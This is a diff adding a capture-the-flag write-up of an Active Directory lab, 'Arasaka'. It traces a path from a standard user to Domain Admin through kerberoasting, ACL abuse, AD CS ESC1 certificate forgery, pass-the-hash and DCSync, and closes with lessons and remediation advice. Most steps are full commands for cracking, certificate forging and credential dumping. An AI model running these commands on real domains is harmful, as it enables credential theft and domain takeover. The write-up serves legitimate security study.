@@ -1,0 +1,216 @@
+#+TITLE: Arasaka
+#+AUTHOR:
+#+DATE: 2026-07-06
+#+OPTIONS: toc:2 num:t ^:nil
+#+STARTUP: showall
+
+* TL;DR
+An easy Active Directory lab from Hack Smarter Labs, played as an assumed
+breach: I start with a standard domain user (=faraday=) and have to reach
+Domain Admin. The path is a pure ACL/kerberos ladder — kerberoast a service
+account, ride =GenericAll= and =GenericWrite= edges from one account to the
+next, land on a principal with enrolment rights on a vulnerable AD CS
+template (ESC1), forge a certificate for a Domain Admin, and pass-the-hash
+onto the DC. The one twist worth remembering: PKINIT with a perfectly valid
+cert still fails if the *target account's* password is expired, so you
+enumerate every member of Domain Admins and pick one that isn't stale.
+
+* The chain
+#+begin_example
+faraday  (assumed-breach standard user)
+   │  kerberoast
+   ▼
+alt.svc  (TGS cracked → GenericAll on Yorinobu)
+   │  password reset
+   ▼
+Yorinobu  (GenericWrite on Soulkiller.svc)
+   │  targeted kerberoast
+   ▼
+Soulkiller.svc  (enrolment rights on an ESC1 template)
+   │  AD CS ESC1 → forge a DA cert
+   ▼
+the_emperor  (2nd Domain Admin; 1st one's password expired) → NT hash
+   │  pass-the-hash + DCSync
+   ▼
+Administrator → root.txt
+#+end_example
+
+* Scope
+- Domain: =hacksmarter.local= · DC: =DC01.hacksmarter.local= ·
+  CA: =hacksmarter-DC01-CA=
+- Starting creds: =faraday:<snip>=
+- The DC address is =$ip= throughout.
+
+#+begin_src sh
+export ip=<dc_ip>
+echo "$ip hacksmarter.local DC01.hacksmarter.local" | sudo tee -a /etc/hosts
+#+end_src
+
+Kerberos and Certipy both care that name resolution matches the SPNs/certs,
+so the hosts entry goes in before anything else.
+
+* Recon
+#+begin_src sh
+rustscan -a $ip -- -sC -sV
+#+end_src
+
+Standard DC surface: DNS (53), Kerberos (88), SMB (139/445), LDAP/LDAPS
+(389/636), Global Catalog (3268/3269), RDP (3389), WinRM (5985), ADWS (9389).
+The LDAPS banner confirms the domain, the DC hostname and the CA name
+(=hacksmarter-DC01-CA= from the certificate issuer) — AD CS is in play.
+
+* Enumeration
+Validate the starting creds and pull the user list:
+
+#+begin_src sh
+nxc smb hacksmarter.local -u 'faraday' -p '<snip>' --shares
+nxc smb hacksmarter.local -u 'faraday' -p '<snip>' --users
+#+end_src
+
+Only =IPC$=, =NETLOGON= and =SYSVOL= are readable, but valid creds are enough
+for an authenticated session. Fifteen users come back, several service
+accounts (=alt.svc=, =Soulkiller.svc=, =kei.svc=, =Silverhand.svc=). The
+=Soulkiller.svc= description ("Certificate managment for soulkiller AI") is
+the first hint that AD CS will matter.
+
+* abuse #1 — kerberoast alt.svc
+Any authenticated user can request a TGS for an SPN-bearing account; the
+encrypted service portion cracks offline if the password is weak.
+
+#+begin_src sh
+nxc ldap hacksmarter.local -u 'faraday' -p '<snip>' --kerberoasting output.txt
+hashcat output.txt /usr/share/wordlists/rockyou.txt
+# → alt.svc:<snip>
+#+end_src
+
+* abuse #2 — GenericAll on Yorinobu
+Collect the graph as =alt.svc= (point the collector at the DC for DNS):
+
+#+begin_src sh
+nxc ldap hacksmarter.local -u 'alt.svc' -p '<snip>' \
+    --bloodhound --collection All --dns-server $ip
+#+end_src
+
+Mark =faraday= and =alt.svc= as owned. Outbound control: =alt.svc= has
+*GenericAll* over =Yorinobu=. =GenericAll= offers two routes. A targeted
+kerberoast of =Yorinobu= came back uncrackable, so I fall back to a direct
+password reset (no need to know the current one):
+
+#+begin_src sh
+net rpc password "yorinobu" "NewPassword2026" \
+    -U "hacksmarter.local"/"alt.svc"%"<snip>" -S "$ip"
+#+end_src
+
+* abuse #3 — GenericWrite on Soulkiller.svc
+Re-check BloodHound as =Yorinobu=: =GenericWrite= over =Soulkiller.svc=.
+=GenericWrite= can't reset a password, but it can write an SPN, which is
+exactly what a targeted kerberoast needs:
+
+#+begin_src sh
+python3 targetedKerberoast.py -v -d 'hacksmarter.local' \
+    -u 'yorinobu' -p 'NewPassword2026'
+hashcat soulkiller_hash.txt /usr/share/wordlists/rockyou.txt
+# → Soulkiller.svc:<snip>
+#+end_src
+
+=Soulkiller.svc= turns out to be in *Certificate Service DCOM Access*. That
+group is a default membership and *not* a privesc by itself — but it confirms
+AD CS is deployed, which is the real lead.
+
+* AD CS — ESC1
+#+begin_src sh
+certipy-ad find -u 'soulkiller.svc' -p '<snip>' -dc-ip $ip -vulnerable -stdout
+#+end_src
+
+- CA: =hacksmarter-DC01-CA=
+- Template =AI_Takeover= is enabled and =Soulkiller.svc= can enrol on it.
+- Flagged *ESC1*: =Enrollee Supplies Subject= is on *and* the template allows
+  Client Authentication.
+
+ESC1 means the requester writes an arbitrary identity into the certificate's
+SAN, and because the template also allows client auth, that certificate
+authenticates as the chosen identity via PKINIT — no manager approval, no
+password. Anyone with enrolment rights can mint a cert for =Administrator= (or
+any DA).
+
+* Administrator — forging the cert (and the stale-account trap)
+First attempt targets =Administrator=. The SID comes from BloodHound; passing
+it with =-sid= makes a modern DC map the cert to the right account even with
+=StrongCertificateBindingEnforcement=.
+
+#+begin_src sh
+certipy-ad req -u 'soulkiller.svc' -p '<snip>' -dc-ip "$ip" \
+    -target 'dc01.hacksmarter.local' -ca 'hacksmarter-DC01-CA' \
+    -template 'AI_Takeover' -upn 'administrator@hacksmarter.local' \
+    -sid 'S-1-5-21-3154413470-3340737026-2748725799-500'
+#+end_src
+
+The cert issues fine, but authenticating with it dies:
+
+#+begin_example
+KDC_ERR_KEY_EXPIRED (Password has expired; change password to reset)
+#+end_example
+
+A certificate proves identity, but PKINIT still runs the KDC's normal
+account-state checks — and =Administrator='s password is expired. ESC1 gets
+you a credential, not a bypass of account policy. BloodHound's Domain Admins
+group has a *second* member, =the_emperor=, so I repeat the abuse against it:
+
+#+begin_src sh
+certipy-ad req -u 'soulkiller.svc' -p '<snip>' -dc-ip "$ip" \
+    -target 'dc01.hacksmarter.local' -ca 'hacksmarter-DC01-CA' \
+    -template 'AI_Takeover' -upn 'the_emperor@hacksmarter.local' \
+    -sid 'S-1-5-21-3154413470-3340737026-2748725799-1601'
+certipy-ad auth -pfx 'the_emperor.pfx' -dc-ip "$ip"
+# → the_emperor  aad3b435...:<snip>
+#+end_src
+
+PKINIT succeeds and Certipy extracts the NT hash from the ticket's PAC.
+
+* Post-exploitation
+Pass-the-hash over WinRM as =the_emperor=:
+
+#+begin_src sh
+evil-winrm -i "$ip" -u 'the_emperor' -H '<snip>'
+#+end_src
+
+=the_emperor= is a genuine DA but =root.txt= lives on =Administrator='s
+desktop, so I DCSync the built-in admin's hash. NetExec doesn't touch
+NTDS.dit directly — it has the DC replicate the account via DRSUAPI, which is
+why DA rights are all that's needed:
+
+#+begin_src sh
+nxc smb "$ip" -u 'the_emperor' -H '<snip>' --ntds --user Administrator
+# → Administrator  <snip>
+#+end_src
+
+The expired-password state only blocks Kerberos pre-auth; it doesn't
+invalidate the stored NT hash, which is still fine for NTLM/pass-the-hash:
+
+#+begin_src sh
+evil-winrm -i "$ip" -u 'Administrator' -H '<snip>'
+#+end_src
+
+Domain fully compromised; =root.txt= read.
+
+* Lessons
+- *A cert is a credential, not a policy bypass.* PKINIT still enforces
+  expired/disabled/locked state at the KDC — enumerate *all* members of a
+  privileged group up front so one stale account doesn't stall the chain.
+- *GenericAll and GenericWrite are both dangerous, differently.* Full reset vs
+  attribute/SPN abuse via targeted kerberoast — audit both as standing ACLs.
+- *A "DCOM access" group membership isn't a privilege.* Here it was only a
+  signal that AD CS was in scope; check what a group actually grants before
+  chasing it.
+- *ESC1 turns any enrolment right into "mint a cert for anyone."* Never
+  combine subject-supplied SANs with client auth on a loosely-enrolled
+  template.
+
+* Remediation
+- Put SPN-bearing accounts on gMSA / PAM-managed rotation to kill
+  kerberoasting.
+- Audit and minimise object-level ACLs (=GenericAll=, =GenericWrite=).
+- On the AD CS template, any one of: disable =Enrollee Supplies Subject=,
+  require manager approval, or tighten enrolment rights — each kills ESC1.
+- Don't leave a stale built-in Administrator next to a live DA; pare Domain
+  Admins membership down to what's needed.
